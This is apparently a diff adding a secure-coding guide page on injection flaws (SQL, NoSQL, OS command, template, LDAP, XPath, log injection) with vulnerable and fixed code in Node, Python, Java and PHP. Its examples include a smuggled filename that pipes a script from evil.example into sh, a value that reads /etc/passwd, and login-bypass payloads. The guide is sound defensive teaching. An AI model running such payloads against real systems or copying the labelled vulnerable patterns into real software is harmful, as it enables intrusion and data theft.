@@ -1,0 +1,431 @@
+---
+title: Injection – SQL, NoSQL, OS command, SSTI & more
+description: Why mixing code and data breaks applications, and how parameterization, allowlists and safe APIs stop SQL, NoSQL, command and template injection.
+sidebar:
+  order: 1
+  label: Injection
+---
+
+{% pagemeta audience="Backend & full-stack developers" time="15 min" level="Intermediate" /%}
+
+Every injection bug has the same root cause: **untrusted data is concatenated into something that an interpreter parses as code** – a SQL statement, a MongoDB filter, a shell command line, a template, an LDAP filter or a log line.
+The fix is equally universal: keep code and data on **separate channels** (parameters, argument arrays, structured APIs) and validate input against an allowlist.
+
+{% aside type="tip" title="TL;DR" %}
+- Never build queries, commands or templates with string concatenation or template literals – use **parameterized queries / bound arguments**.
+- Identifiers (table, column, sort direction) cannot be parameterized → map them through an **allowlist**.
+- Validate **types and shape** of every input with a schema (zod, joi, Pydantic, Bean Validation) – this kills NoSQL operator injection.
+- Use `execFile`/`spawn` with argument arrays instead of `exec`; never `shell=True`.
+- Run the app with a **least-privilege DB account**. A WAF is defense in depth, not a fix.
+{% /aside %}
+
+## How it works
+
+The interpreter cannot tell which part of the string came from the developer and which came from the attacker. A single quote closes the developer's string literal and everything after it becomes SQL.
+
+```mermaid
+sequenceDiagram
+    autonumber
+    actor A as Attacker
+    participant App as Login API
+    participant DB as Database
+    A->>App: POST /login  username = admin' --   password = x
+    App->>App: Build SQL by concatenation
+    Note over App: SELECT * FROM users<br/>WHERE username = 'admin' --' AND password_hash = '...'
+    App->>DB: Execute query
+    Note over DB: Everything after -- is a comment,<br/>so the password check disappears
+    DB-->>App: Row for user admin
+    App-->>A: 200 OK + session for admin
+```
+
+| Injection type | Interpreter | Typical payload | Primary defense |
+| --- | --- | --- | --- |
+| SQL injection | RDBMS (Postgres, MySQL, MSSQL …) | `' OR '1'='1`, `' UNION SELECT …` | Parameterized queries |
+| NoSQL injection | MongoDB query engine | `{"$ne": null}`, `{"$where": "…"}` | Type/schema validation, no operator objects from input |
+| OS command injection | `/bin/sh`, `cmd.exe` | `; cat /etc/passwd`, `$(id)` | Argument arrays, no shell |
+| Server-side template injection (SSTI) | Jinja2, Twig, Freemarker, EJS … | `{{7*7}}` | Never compile user input as a template |
+| LDAP injection | LDAP filter parser | `*)(uid=*))(\|(uid=*` | RFC 4515 escaping / filter builders |
+| XPath injection | XPath engine | `' or '1'='1` | Parameterized XPath (variable resolvers) |
+| Log / CRLF injection | Log viewers, HTTP/SMTP parsers | `%0d%0a` (CR LF) | Structured logging, reject CR/LF |
+
+## SQL injection
+
+### Node.js (pg, mysql2)
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```ts
+// node-postgres – template literal builds the SQL text
+const { rows } = await pool.query(
+  `SELECT id, email FROM users WHERE email = '${req.query.email}'`
+);
+
+// mysql2 – same problem with string concatenation
+const [users] = await conn.query(
+  "SELECT * FROM users WHERE id = " + req.params.id
+);
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```ts
+// node-postgres – $1 placeholders, values travel separately
+const { rows } = await pool.query(
+  'SELECT id, email FROM users WHERE email = $1',
+  [req.query.email]
+);
+
+// mysql2 – execute() uses server-side prepared statements
+const [users] = await conn.execute(
+  'SELECT * FROM users WHERE id = ?',
+  [req.params.id]
+);
+```
+{% /tabitem %}
+{% /tabs %}
+
+- The vulnerable version lets the attacker close the string literal and append arbitrary SQL (`' OR '1'='1`, `UNION SELECT`, stacked queries where supported).
+- With placeholders the driver sends the SQL text and the values separately – the value is **never parsed as SQL**, whatever characters it contains.
+
+### Python (psycopg, sqlite3)
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```py
+# f-strings / % formatting build the SQL text
+cur.execute(f"SELECT * FROM orders WHERE customer_id = {customer_id}")
+cur.execute("SELECT * FROM users WHERE name = '%s'" % name)
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```py
+# psycopg (PostgreSQL): %s is a placeholder, NOT string formatting
+cur.execute("SELECT * FROM orders WHERE customer_id = %s", (customer_id,))
+
+# sqlite3: ? or :named placeholders
+cur.execute("SELECT * FROM users WHERE name = :name", {"name": name})
+```
+{% /tabitem %}
+{% /tabs %}
+
+- In psycopg the `%s` placeholder looks like Python formatting – the difference is that the values are passed as the **second argument** to `execute()`, never with the `%` operator.
+
+### Java (JDBC, JPA) and PHP (PDO)
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```java
+// JDBC
+String sql = "SELECT * FROM accounts WHERE owner = '" + owner + "'";
+ResultSet rs = connection.createStatement().executeQuery(sql);
+
+// JPA/JPQL is injectable too when concatenated
+em.createQuery("SELECT u FROM User u WHERE u.email = '" + email + "'");
+```
+```php
+<?php
+$rows = $pdo->query("SELECT * FROM products WHERE category = '" . $_GET['cat'] . "'");
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```java
+// JDBC PreparedStatement
+PreparedStatement ps = connection.prepareStatement(
+    "SELECT * FROM accounts WHERE owner = ?");
+ps.setString(1, owner);
+ResultSet rs = ps.executeQuery();
+
+// JPA named parameter
+User user = em.createQuery(
+        "SELECT u FROM User u WHERE u.email = :email", User.class)
+    .setParameter("email", email)
+    .getSingleResult();
+```
+```php
+<?php
+$pdo->setAttribute(PDO::ATTR_EMULATE_PREPARES, false); // real prepared statements
+$stmt = $pdo->prepare('SELECT * FROM products WHERE category = :cat');
+$stmt->execute(['cat' => $_GET['cat']]);
+$rows = $stmt->fetchAll();
+```
+{% /tabitem %}
+{% /tabs %}
+
+### ORM escape hatches
+
+ORMs parameterize by default, but every ORM has a raw-SQL escape hatch – and that is where injection comes back.
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```ts
+// Prisma – the *Unsafe variants take a plain string
+await prisma.$queryRawUnsafe(
+  `SELECT * FROM "User" WHERE email = '${email}'`
+);
+
+// Sequelize – literal() inserts raw SQL
+await User.findAll({
+  where: sequelize.literal(`email = '${email}'`),
+});
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```ts
+// Prisma – tagged template: interpolations become bind parameters
+await prisma.$queryRaw`SELECT * FROM "User" WHERE email = ${email}`;
+
+// Sequelize – raw query with replacements (or just use the query builder)
+await sequelize.query('SELECT * FROM users WHERE email = :email', {
+  replacements: { email },
+  type: QueryTypes.SELECT,
+});
+await User.findAll({ where: { email } });
+```
+{% /tabitem %}
+{% /tabs %}
+
+- `$queryRaw` is a **tagged template**: Prisma receives the SQL fragments and the values separately. `$queryRawUnsafe` receives one finished string – it is only acceptable with explicit `$1` placeholders and a values argument.
+- Grep your codebase for `queryRawUnsafe`, `executeRawUnsafe`, `literal(`, `.raw(`, `createNativeQuery(` and string concatenation inside `query(`.
+
+### Dynamic identifiers → allowlist
+
+Placeholders work for **values** only. Table names, column names, `ORDER BY` fields and `ASC`/`DESC` cannot be bound, so map user input to a fixed set:
+
+```ts
+const SORTABLE = { name: 'name', created: 'created_at', price: 'price_cents' } as const;
+const column = SORTABLE[req.query.sort as keyof typeof SORTABLE] ?? 'created_at';
+const direction = req.query.dir === 'asc' ? 'ASC' : 'DESC';
+
+const { rows } = await pool.query(
+  `SELECT id, name FROM products ORDER BY ${column} ${direction} LIMIT $1`,
+  [Math.min(Number(req.query.limit) || 20, 100)]
+);
+```
+
+In Python, psycopg offers `psycopg.sql.Identifier` to quote identifiers safely – still combine it with an allowlist.
+
+### Blind and time-based SQL injection
+
+When the application never shows query results or errors, attackers still extract data **one bit at a time**:
+
+- **Boolean-based blind:** `' AND SUBSTRING(password_hash,1,1)='a' --` → the page differs depending on whether the condition is true.
+- **Time-based blind:** inject a conditional delay (e.g. `pg_sleep(5)` in PostgreSQL, `SLEEP(5)` in MySQL) and measure response time.
+- **Out-of-band:** make the database trigger a DNS/HTTP request to an attacker-controlled server.
+
+"We don't display errors" is therefore **not** a mitigation – tools such as sqlmap automate blind extraction.
+
+## NoSQL injection (MongoDB)
+
+With `express.json()` the attacker controls not just strings but whole **objects**. Query operators such as `$ne`, `$gt` or `$regex` sneak into the filter.
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```ts
+// Body: { "username": "admin", "password": { "$ne": null } }
+app.post('/login', async (req, res) => {
+  const user = await db.collection('users').findOne({
+    username: req.body.username,
+    password: req.body.password, // object with $ne matches any password
+  });
+  if (user) return startSession(req, res, user);
+  res.sendStatus(401);
+});
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```ts
+import { z } from 'zod';
+
+const Login = z.object({
+  username: z.string().min(1).max(64),
+  password: z.string().min(1).max(256),
+});
+
+app.post('/login', async (req, res) => {
+  const parsed = Login.safeParse(req.body);
+  if (!parsed.success) return res.sendStatus(400);
+  const { username, password } = parsed.data;
+
+  const user = await db.collection('users').findOne({ username: { $eq: username } });
+  // Compare against a password hash – never query by password
+  if (user && (await argon2.verify(user.passwordHash, password))) {
+    return startSession(req, res, user);
+  }
+  res.sendStatus(401);
+});
+```
+{% /tabitem %}
+{% /tabs %}
+
+- The schema guarantees `username` and `password` are **strings**, so operator objects are rejected with 400.
+- With Mongoose, `mongoose.set('sanitizeFilter', true)` additionally wraps nested `$` operators in `$eq`.
+- Avoid `$where`, `$function` and `mapReduce` with user input – they execute JavaScript on the server.
+
+## OS command injection
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```ts
+import { exec } from 'node:child_process';
+
+// filename = "photo.png; curl https://evil.example/x.sh | sh"
+exec(`convert uploads/${req.body.filename} -resize 200x200 thumbs/out.png`);
+```
+```py
+import subprocess
+subprocess.run(f"ping -c 1 {host}", shell=True)  # host = "8.8.8.8 && cat /etc/passwd"
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```ts
+import { execFile } from 'node:child_process';
+
+const name = z.string().regex(/^[\w-]{1,64}\.(png|jpe?g)$/).parse(req.body.filename);
+// No shell: each array element is passed as one argv entry
+execFile('convert', [`uploads/${name}`, '-resize', '200x200', 'thumbs/out.png']);
+```
+```py
+import ipaddress, subprocess
+ip = str(ipaddress.ip_address(host))          # validate: must be an IP address
+subprocess.run(["ping", "-c", "1", ip], check=True, timeout=5)
+```
+{% /tabitem %}
+{% /tabs %}
+
+- `exec()` and `shell=True` hand the whole string to `/bin/sh`, which interprets `;`, `&&`, `|`, backticks and `$()`.
+- `execFile`/`spawn` (Node) and list arguments (Python) bypass the shell. Still validate input: **argument injection** (a value starting with `-`) can change the program's behaviour – an allowlist regex, a fixed path prefix and `--` (end of options, where the program supports it) help.
+- Best of all: use a library instead of a process (e.g. `sharp` for images, `dns.promises` instead of `nslookup`).
+
+## Server-side template injection (SSTI)
+
+SSTI happens when user input becomes **part of the template source** instead of being passed as a variable. Template engines are often powerful enough to reach the runtime, so SSTI frequently ends in remote code execution.
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```py
+from flask import Flask, request, render_template_string
+app = Flask(__name__)
+
+@app.get("/hello")
+def hello():
+    name = request.args.get("name", "")
+    # name = "{{7*7}}" renders "Hello 49" – the template engine evaluates input
+    return render_template_string("Hello " + name)
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```py
+from flask import Flask, request, render_template_string
+app = Flask(__name__)
+
+@app.get("/hello")
+def hello():
+    name = request.args.get("name", "")
+    # Fixed template, user input is only a variable (and autoescaped)
+    return render_template_string("Hello {{ name }}", name=name)
+```
+{% /tabitem %}
+{% /tabs %}
+
+Template syntax itself is fine when it lives **in files you control** – the problem is only ever user-controlled template *source*:
+
+```jinja {% process=false %}
+{% if user.is_admin %}Admin panel{% endif %}
+Hello {{ user.name }}
+```
+
+- Same pattern in Node: never pass user input to `ejs.render()`, `pug.compile()`, `Handlebars.compile()` or `new Function()`/`eval()`.
+- If users must author templates (e.g. e-mail templates in a CMS), use a logic-less engine or a **sandboxed** environment (Jinja2 `SandboxedEnvironment`) – and treat it as high-risk anyway.
+
+## LDAP and XPath injection (brief)
+
+- **LDAP:** `(&(uid=${user})(userPassword=${pw}))` with `user = *)(uid=*))(|(uid=*` rewrites the filter. Escape special characters per RFC 4515 (`*`, `(`, `)`, `\`, NUL) using your library's encoder or a filter builder (e.g. Spring LDAP `LdapQueryBuilder.query().where("uid").is(user)`), and bind with the user's credentials instead of comparing passwords in a filter.
+- **XPath:** `//user[name='" + u + "' and pass='" + p + "']` is SQL injection for XML. Use XPath variables (`javax.xml.xpath.XPathVariableResolver` in Java) or avoid XPath over user-controlled queries entirely.
+
+## Log injection and header injection (CRLF)
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Vulnerable" %}
+```ts
+// username = "bob\n2026-01-01T10:00:00Z INFO Login succeeded user=admin"
+console.log(`${new Date().toISOString()} WARN Login failed user=${req.body.username}`);
+```
+{% /tabitem %}
+{% tabitem label="✅ Safer" %}
+```ts
+import pino from 'pino';
+const log = pino();
+
+// JSON logging: newlines are escaped inside the string value
+log.warn({ event: 'auth.login_failed', username: String(req.body.username).slice(0, 64) },
+  'Login failed');
+```
+{% /tabitem %}
+{% /tabs %}
+
+- **Log injection (CWE-117):** CR/LF in input forges fake log lines, hides attacks or exploits log viewers (e.g. HTML/JS in a web-based log UI). Structured (JSON) logs and encoding on output fix it – see [Errors, logging & monitoring](/backend/errors-logging-monitoring/).
+- **HTTP header injection / response splitting (CWE-113):** CR/LF in a header value can start new headers or a new response. Modern runtimes (e.g. Node.js `res.setHeader`) reject CR/LF in header values, but still validate redirect targets and anything you copy into headers.
+- **E-mail header injection:** `\r\nBcc: victims@…` in a "name" or "subject" field passed to a raw mail API (e.g. PHP `mail()` additional headers). Use a mail library that builds headers for you.
+
+## Defenses beyond parameterization
+
+| Layer | What to do | Why |
+| --- | --- | --- |
+| **Input validation** | Schema-validate type, length, format, range with an allowlist mindset (zod, joi, Pydantic, Bean Validation). | Rejects operator objects, unexpected types and obviously malicious input early. Not a replacement for parameterization. |
+| **Least privilege** | App DB user has only `SELECT/INSERT/UPDATE/DELETE` on its own schema – no `DROP`, no superuser, no `FILE`/`xp_cmdshell`. Separate read-only accounts for reporting. | Limits the blast radius when an injection is found. |
+| **Stored procedures** | Only safe if the procedure itself does **not** build dynamic SQL (`EXEC`/`EXECUTE` with concatenation). | Stored procedures are not automatically injection-proof. |
+| **Error handling** | Generic error messages to clients, details only in logs. | Database errors are reconnaissance for attackers. |
+| **WAF** | Defense in depth only – signatures are bypassable via encoding, comments and alternative syntax. | Buys time; never the fix. |
+
+{% aside type="caution" title="Escaping is not parameterization" %}
+Hand-written escaping (`replace("'", "''")`) misses edge cases (character sets, numeric contexts without quotes, backslashes). Use the driver's placeholders; use escaping APIs only for identifiers when no other option exists.
+{% /aside %}
+
+## Prevention checklist
+
+- All SQL uses placeholders (`$1`, `?`, `:name`) or ORM query builders – no string concatenation, no template literals.
+- Raw-SQL escape hatches (`$queryRawUnsafe`, `literal()`, `createNativeQuery`) are banned by lint rules or reviewed explicitly.
+- Dynamic identifiers and sort orders go through an allowlist map.
+- Every request body/query/param is validated by a schema (types, lengths, enums) before use.
+- No `exec`, `shell=True`, `os.system`, `Runtime.exec(String)` with user input; use argument arrays or libraries.
+- User input is never compiled as a template or passed to `eval`/`new Function`.
+- Logs are structured (JSON); CR/LF is stripped or encoded where text formats are unavoidable.
+- Database accounts follow least privilege; errors are generic towards clients.
+
+## How to test / detect
+
+- **Manual:** submit `'`, `"`, `)`, `;`, `--`, `{"$ne":null}`, `{{7*7}}`, `${7*7}`, `; sleep 5`, `%0d%0a` and watch for errors, changed behaviour or delays.
+- **Burp Suite / OWASP ZAP:** active scanners detect many SQLi, command injection and SSTI cases; Burp Collaborator helps with blind/out-of-band variants.
+- **sqlmap:** automated detection and exploitation of SQL injection (only against systems you are authorized to test).
+- **SAST:** Semgrep and CodeQL have taint-tracking rules that follow request data into `query`, `exec`, `render_template_string` and similar sinks.
+- **Code review grep:** `` query(` ``, `+ req.`, `queryRawUnsafe`, `exec(`, `shell=True`, `render_template_string(`, `eval(`.
+
+## Mapping
+
+| Weakness | CWE | OWASP Top 10:2025 | CIA | Typical severity |
+| --- | --- | --- | --- | --- |
+| SQL injection | [CWE-89](https://cwe.mitre.org/data/definitions/89.html) | [A05 Injection](https://owasp.org/Top10/2025/A05_2025-Injection/) | C, I, A | {% severity level="critical" /%} |
+| NoSQL / data query injection | [CWE-943](https://cwe.mitre.org/data/definitions/943.html) | A05 Injection | C, I | {% severity level="high" /%} |
+| OS command injection | [CWE-78](https://cwe.mitre.org/data/definitions/78.html), [CWE-77](https://cwe.mitre.org/data/definitions/77.html) | A05 Injection | C, I, A | {% severity level="critical" /%} |
+| Server-side template injection | [CWE-1336](https://cwe.mitre.org/data/definitions/1336.html), [CWE-94](https://cwe.mitre.org/data/definitions/94.html) | A05 Injection | C, I, A | {% severity level="critical" /%} |
+| LDAP injection | [CWE-90](https://cwe.mitre.org/data/definitions/90.html) | A05 Injection | C, I | {% severity level="high" /%} |
+| XPath injection | [CWE-643](https://cwe.mitre.org/data/definitions/643.html) | A05 Injection | C | {% severity level="medium" /%} |
+| Log injection | [CWE-117](https://cwe.mitre.org/data/definitions/117.html) | A09 Security Logging and Alerting Failures | I | {% severity level="medium" /%} |
+| HTTP header injection / CRLF | [CWE-113](https://cwe.mitre.org/data/definitions/113.html), [CWE-93](https://cwe.mitre.org/data/definitions/93.html) | A05 Injection | I | {% severity level="medium" /%} |
+
+SQL injection (CWE-89) ranks **#2** and OS command injection (CWE-78) **#9** in the [2025 CWE Top 25](/risks/cwe-top-25/).
+
+{% linkcard title="Next: Access control" href="/backend/access-control/" description="IDOR/BOLA, BFLA, mass assignment and multi-tenant isolation." /%}
+
+## References
+
+- [OWASP Top 10:2025 – A05 Injection](https://owasp.org/Top10/2025/A05_2025-Injection/)
+- [OWASP SQL Injection Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html)
+- [OWASP Query Parameterization Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Query_Parameterization_Cheat_Sheet.html)
+- [OWASP OS Command Injection Defense Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/OS_Command_Injection_Defense_Cheat_Sheet.html)
+- [OWASP LDAP Injection Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/LDAP_Injection_Prevention_Cheat_Sheet.html)
+- [OWASP Input Validation Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Input_Validation_Cheat_Sheet.html)
+- PortSwigger Web Security Academy: [SQL injection](https://portswigger.net/web-security/sql-injection), [Blind SQL injection](https://portswigger.net/web-security/sql-injection/blind), [NoSQL injection](https://portswigger.net/web-security/nosql-injection), [OS command injection](https://portswigger.net/web-security/os-command-injection), [SSTI](https://portswigger.net/web-security/server-side-template-injection)
+- [Prisma docs – Raw queries](https://www.prisma.io/docs/orm/prisma-client/using-raw-sql/raw-queries)
+- [node-postgres – Parameterized queries](https://node-postgres.com/features/queries)
+- [Node.js child_process](https://nodejs.org/api/child_process.html), [Python subprocess](https://docs.python.org/3/library/subprocess.html)
+- [Jinja2 Sandbox](https://jinja.palletsprojects.com/en/stable/sandbox/)
